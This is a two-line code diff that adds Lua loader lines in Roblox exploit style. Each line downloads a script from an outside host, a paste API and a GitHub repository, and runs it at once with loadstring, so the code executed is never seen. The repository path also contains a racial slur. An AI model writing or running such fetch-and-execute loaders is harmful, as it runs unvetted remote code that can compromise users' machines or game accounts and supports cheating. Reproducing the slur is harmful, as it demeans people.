@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/gbaecIjP43YL0PWE/raw", true))()
+loadstring(game:HttpGet("https://github.com/znxscripts/src-niggas/tree/main"))()
